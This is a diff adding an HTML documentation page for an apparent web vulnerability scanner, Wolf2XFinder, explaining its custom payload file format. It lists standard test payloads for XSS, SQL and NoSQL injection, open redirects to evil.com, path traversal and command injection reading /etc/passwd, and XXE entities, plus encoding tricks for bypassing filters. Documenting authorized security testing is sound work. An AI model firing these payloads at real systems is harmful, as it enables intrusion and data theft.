@@ -1,0 +1,436 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Wolf2XFinder - Custom Payloads</title>
+  <link rel="stylesheet" href="styles.css" />
+  <style>
+    .payloads-hero {
+      min-height: auto;
+      padding: 80px 0 40px;
+    }
+    .payloads-hero h1 {
+      font-size: 48px;
+    }
+    .payload-category {
+      border: 1px solid var(--grid);
+      margin-bottom: 20px;
+    }
+    .payload-category-header {
+      background: rgba(0,0,0,0.15);
+      padding: 16px 20px;
+      border-bottom: 1px solid var(--grid);
+    }
+    .payload-category-header h3 {
+      margin: 0;
+      color: var(--accent);
+    }
+    .payload-category-content {
+      padding: 20px;
+    }
+    .payload-list {
+      list-style: none;
+      padding: 0;
+      margin: 0;
+    }
+    .payload-list li {
+      border-left: 2px solid var(--accent);
+      padding: 8px 12px;
+      margin-bottom: 8px;
+      background: rgba(0,0,0,0.08);
+      font-family: Consolas, monospace;
+      font-size: 13px;
+      word-break: break-all;
+    }
+    .format-box {
+      border: 1px solid var(--accent);
+      padding: 20px;
+      margin: 20px 0;
+    }
+    .format-box h4 {
+      color: var(--accent);
+      margin: 0 0 12px 0;
+    }
+    .marker-info {
+      background: rgba(163, 125, 55, 0.15);
+      border: 1px solid var(--accent);
+      padding: 12px 16px;
+      margin: 16px 0;
+    }
+    .marker-info code {
+      background: rgba(0,0,0,0.3);
+      padding: 2px 6px;
+    }
+    .template-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+      gap: 16px;
+      margin: 20px 0;
+    }
+    .template-card {
+      border: 1px solid var(--grid);
+      padding: 16px;
+    }
+    .template-card h4 {
+      color: var(--accent);
+      margin: 0 0 8px 0;
+    }
+    .template-card .desc {
+      font-size: 13px;
+      color: var(--muted);
+      margin-bottom: 12px;
+    }
+    .warning-box {
+      border: 1px solid #dc3545;
+      padding: 16px;
+      margin: 20px 0;
+    }
+    .warning-box::before {
+      content: "Warning: ";
+      color: #dc3545;
+      font-weight: 800;
+    }
+    .encoding-table {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 16px 0;
+    }
+    .encoding-table th,
+    .encoding-table td {
+      border: 1px solid var(--grid);
+      padding: 10px;
+      text-align: left;
+      font-size: 14px;
+    }
+    .encoding-table th {
+      background: rgba(0,0,0,0.15);
+      color: var(--accent);
+    }
+    .encoding-table code {
+      font-size: 12px;
+    }
+  </style>
+</head>
+<body>
+  <header class="header">
+    <div class="header-inner">
+      <div class="brand">
+        <a href="index.html">
+          <img class="logo" src="images/logo/wolf2xfinder.png" alt="Wolf2XFinder" />
+        </a>
+      </div>
+      <nav class="nav">
+        <a href="Install.html">Install</a>
+        <a href="Scan.html">Scan</a>
+        <a href="Payloads.html">Payloads</a>
+        <a href="Reports.html">Reports</a>
+      </nav>
+    </div>
+  </header>
+
+  <section class="hero payloads-hero">
+    <div class="hero-bg" aria-hidden="true"></div>
+    <div class="hero-inner">
+      <div class="hero-top">
+        <div class="hero-left">
+          <h1>Custom Payloads</h1>
+          <p>Create and use custom vulnerability testing payloads with Wolf2XFinder.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <main class="container">
+
+    <section class="card">
+      <h2>Payload File Format</h2>
+      <p>Payload files are simple text files with one payload per line. Wolf2XFinder supports several formats:</p>
+      
+      <div class="format-box">
+        <h4>Format 1: Simple Payloads</h4>
+        <p>One payload per line without type specification (uses default type):</p>
+        <div class="codeblock">
+          <pre><code>' OR '1'='1
+&lt;script&gt;alert(1)&lt;/script&gt;
+../../../etc/passwd</code></pre>
+        </div>
+      </div>
+
+      <div class="format-box">
+        <h4>Format 2: Typed Payloads</h4>
+        <p>Specify the vulnerability type with each payload:</p>
+        <div class="codeblock">
+          <pre><code>xss:&lt;script&gt;alert(1)&lt;/script&gt;
+sqli:' OR '1'='1' --
+open_redirect:https://evil.com</code></pre>
+        </div>
+      </div>
+
+      <div class="format-box">
+        <h4>Format 3: Comments and Metadata</h4>
+        <p>Use <code>#</code> or <code>//</code> for comments:</p>
+        <div class="codeblock">
+          <pre><code># XSS payloads for detection
+xss:&lt;script&gt;alert(1)&lt;/script&gt;
+// Time-based SQL injection
+sqli:' OR SLEEP(5) --</code></pre>
+        </div>
+      </div>
+
+      <div class="marker-info">
+        <strong>Marker Support:</strong> Use <code>{marker}</code> in payloads for automatic unique identifier insertion. This helps identify which payload triggered a response.
+        <br>Example: <code>xss:&lt;script&gt;alert('{marker}')&lt;/script&gt;</code>
+      </div>
+    </section>
+
+    <section class="card">
+      <h2>Payload Categories</h2>
+
+      <div class="payload-category">
+        <div class="payload-category-header">
+          <h3><img src="images/svg/icon-fire.svg" alt="XSS" width="20" height="20" style="vertical-align:middle;margin-right:8px;">Cross-Site Scripting (XSS)</h3>
+        </div>
+        <div class="payload-category-content">
+          <p>Test for XSS vulnerabilities with various vector types:</p>
+          <ul class="payload-list">
+            <li><code>&lt;script&gt;alert('{marker}')&lt;/script&gt;</code> - Basic script tag</li>
+            <li><code>"&gt;&lt;script&gt;alert('{marker}')&lt;/script&gt;</code> - Breaking out of attributes</li>
+            <li><code>'-alert('{marker}')-'</code> - JavaScript injection</li>
+            <li><code>&lt;img src=x onerror=alert('{marker}')&gt;</code> - Image error handler</li>
+            <li><code>&lt;svg onload=alert('{marker}')&gt;</code> - SVG load handler</li>
+            <li><code>javascript:alert('{marker}')</code> - JavaScript protocol</li>
+            <li><code>&lt;body onload=alert('{marker}')&gt;</code> - Body onload event</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="payload-category">
+        <div class="payload-category-header">
+          <h3><img src="images/svg/icon-injection.svg" alt="SQL Injection" width="20" height="20" style="vertical-align:middle;margin-right:8px;">SQL Injection</h3>
+        </div>
+        <div class="payload-category-content">
+          <p>Test for SQL injection in various database systems:</p>
+          <ul class="payload-list">
+            <li><code>' OR '1'='1' --</code> - Basic boolean-based</li>
+            <li><code>' OR '1'='1' /*</code> - Comment variant</li>
+            <li><code>1' AND 1=1 --</code> - Numeric injection</li>
+            <li><code>1' AND SLEEP(5) --</code> - MySQL time-based</li>
+            <li><code>1'; WAITFOR DELAY '0:0:5' --</code> - MSSQL time-based</li>
+            <li><code>1' AND pg_sleep(5) --</code> - PostgreSQL time-based</li>
+            <li><code>' UNION SELECT NULL,NULL --</code> - UNION-based</li>
+            <li><code>' OR 1=1 LIMIT 1 --</code> - LIMIT-based</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="payload-category">
+        <div class="payload-category-header">
+          <h3><img src="images/svg/icon-redirect.svg" alt="Open Redirect" width="20" height="20" style="vertical-align:middle;margin-right:8px;">Open Redirect</h3>
+        </div>
+        <div class="payload-category-content">
+          <p>Test for unvalidated redirects and forwards:</p>
+          <ul class="payload-list">
+            <li><code>https://evil.com</code> - Direct redirect</li>
+            <li><code>//evil.com</code> - Protocol-relative</li>
+            <li><code>/\/evil.com</code> - Path traversal variant</li>
+            <li><code>%2f%2fevil.com</code> - URL encoded slashes</li>
+            <li><code>https://example.com.evil.com</code> - Subdomain takeover</li>
+            <li><code>javascript:alert(document.domain)</code> - JavaScript pseudo-protocol</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="payload-category">
+        <div class="payload-category-header">
+          <h3><img src="images/svg/icon-folder.svg" alt="Directory Traversal" width="20" height="20" style="vertical-align:middle;margin-right:8px;">Directory Traversal</h3>
+        </div>
+        <div class="payload-category-content">
+          <p>Test for path traversal vulnerabilities:</p>
+          <ul class="payload-list">
+            <li><code>../../../etc/passwd</code> - Basic traversal</li>
+            <li><code>..\..\..\windows\win.ini</code> - Windows traversal</li>
+            <li><code>%2e%2e%2fetc%2fpasswd</code> - URL encoded</li>
+            <li><code>....//....//etc/passwd</code> - Double encoding bypass</li>
+            <li><code>..%252f..%252fetc/passwd</code> - Double URL encoding</li>
+            <li><code>/var/www/../../../etc/passwd</code> - Absolute path variant</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="payload-category">
+        <div class="payload-category-header">
+          <h3><img src="images/svg/icon-unlock.svg" alt="Command Injection" width="20" height="20" style="vertical-align:middle;margin-right:8px;">Command Injection</h3>
+        </div>
+        <div class="payload-category-content">
+          <p>Test for OS command injection:</p>
+          <ul class="payload-list">
+            <li><code>; cat /etc/passwd</code> - Semicolon separator</li>
+            <li><code>| whoami</code> - Pipe operator</li>
+            <li><code>`id`</code> - Backtick execution</li>
+            <li><code>$(uname -a)</code> - Command substitution</li>
+            <li><code>& ping -c 4 127.0.0.1</code> - Background execution</li>
+            <li><code>|| ls -la</code> - OR operator</li>
+            <li><code>&& dir</code> - AND operator</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+    <section class="card">
+      <h2>Using Custom Payloads</h2>
+      <p>Load your custom payload file during a scan:</p>
+      <div class="codeblock">
+        <button class="copy" data-copy-target="payloadCmd">Copy</button>
+        <pre id="payloadCmd"><code>wolf2xfinder scan https://example.com -p payloads.txt --formats json</code></pre>
+      </div>
+
+      <h3>Python API Usage</h3>
+      <p>Programmatically add payloads in Python:</p>
+      <div class="codeblock">
+        <button class="copy" data-copy-target="payloadApi">Copy</button>
+        <pre id="payloadApi"><code>from wolf2xfinder.payloads.registry import payload
+from wolf2xfinder.core.scanner import ScanConfig, Wolf2XFinder
+
+# Initialize scanner
+finder = Wolf2XFinder(ScanConfig(url="https://example.com"))
+
+# Add payloads from file
+finder.add_payloads("xss", payload("xss_payloads.txt"))
+finder.add_payloads("sqli", payload("sqli_payloads.txt"))
+
+# Run scan
+results = finder.scan_all()
+
+# Process results
+for finding in results.findings:
+    print(f"[{finding.severity}] {finding.type}: {finding.url}")</code></pre>
+      </div>
+    </section>
+
+    <section class="card">
+      <h2>Payload Encoding Techniques</h2>
+      <table class="encoding-table">
+        <thead>
+          <tr>
+            <th>Technique</th>
+            <th>Original</th>
+            <th>Encoded</th>
+            <th>Use Case</th>
+          </tr>
+        </thead>
+        <tbody>
+          <tr>
+            <td>URL Encoding</td>
+            <td><code>&lt;script&gt;</code></td>
+            <td><code>%3Cscript%3E</code></td>
+            <td>Bypass filters, WAFs</td>
+          </tr>
+          <tr>
+            <td>HTML Entities</td>
+            <td><code>&lt;script&gt;</code></td>
+            <td><code>&amp;lt;script&amp;gt;</code></td>
+            <td>HTML context injection</td>
+          </tr>
+          <tr>
+            <td>Unicode</td>
+            <td><code>'</code></td>
+            <td><code>%u0027</code></td>
+            <td>Bypass filters</td>
+          </tr>
+          <tr>
+            <td>Double URL Encode</td>
+            <td><code>/</code></td>
+            <td><code>%252f</code></td>
+            <td>Nested decoding bypass</td>
+          </tr>
+          <tr>
+            <td>Base64</td>
+            <td><code>alert(1)</code></td>
+            <td><code>YWxlcnQoMSk=</code></td>
+            <td>Data URI schemes</td>
+          </tr>
+          <tr>
+            <td>Case Variation</td>
+            <td><code>&lt;SCRIPT&gt;</code></td>
+            <td><code>&lt;ScRiPt&gt;</code></td>
+            <td>Case-insensitive bypass</td>
+          </tr>
+        </tbody>
+      </table>
+    </section>
+
+    <section class="card">
+      <h2>Payload Templates</h2>
+      <p>Pre-built templates for common scenarios:</p>
+      <div class="template-grid">
+        <div class="template-card">
+          <h4>Authentication Bypass</h4>
+          <div class="desc">Test login forms for authentication bypass vulnerabilities</div>
+          <div class="codeblock">
+            <pre><code># Authentication bypass payloads
+sqli:' OR '1'='1' --
+sqli:' OR 1=1 --
+sqli:admin'--
+sqli:' OR 1=1 LIMIT 1 --</code></pre>
+          </div>
+        </div>
+        <div class="template-card">
+          <h4>DOM XSS</h4>
+          <div class="desc">Client-side XSS through DOM manipulation</div>
+          <div class="codeblock">
+            <pre><code># DOM-based XSS
+xss:#&lt;img src=x onerror=alert(1)&gt;
+xss:javascript:alert(1)
+xss:';alert(1);//
+xss:%3Cscript%3Ealert(1)%3C/script%3E</code></pre>
+          </div>
+        </div>
+        <div class="template-card">
+          <h4>NoSQL Injection</h4>
+          <div class="desc">MongoDB and other NoSQL database injection</div>
+          <div class="codeblock">
+            <pre><code># NoSQL injection
+nosql:{"$gt": ""}
+nosql:{"$ne": null}
+nosql:' || 'a'=='a
+nosql:" || "a"=="a</code></pre>
+          </div>
+        </div>
+        <div class="template-card">
+          <h4>XXE Detection</h4>
+          <div class="desc">XML External Entity injection payloads</div>
+          <div class="codeblock">
+            <pre><code># XXE payloads
+xxe:&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;]&gt;
+xxe:&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM "http://evil.com"&gt;]&gt;</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="card">
+      <h2>Creating Effective Payloads</h2>
+      <div class="warning-box">
+        Only use these payloads on systems you own or have explicit permission to test. Unauthorized testing is illegal.
+      </div>
+      <ul>
+        <li><strong>Use {marker}:</strong> Always include markers for response identification</li>
+        <li><strong>Start simple:</strong> Begin with basic payloads, increase complexity as needed</li>
+        <li><strong>Context matters:</strong> Choose payloads appropriate for the injection context (HTML, JS, URL, etc.)</li>
+        <li><strong>Encode wisely:</strong> Use encoding when raw payloads are filtered</li>
+        <li><strong>Polyglots:</strong> Use multi-context payloads that work in multiple scenarios</li>
+        <li><strong>Keep updated:</strong> Regularly update with new bypass techniques</li>
+      </ul>
+    </section>
+
+    <footer class="footer">
+      <div class="footer-image"><img src="images/footer.png" alt="Cyber Wolf Team" /></div>
+      <div>Cyber Wolf Team - www.cyberwolf.pro</div>
+      <div class="muted">Use only on systems you own or where you have explicit permission.</div>
+    </footer>
+  </main>
+
+  <script src="scripts.js"></script>
+</body>
+</html>
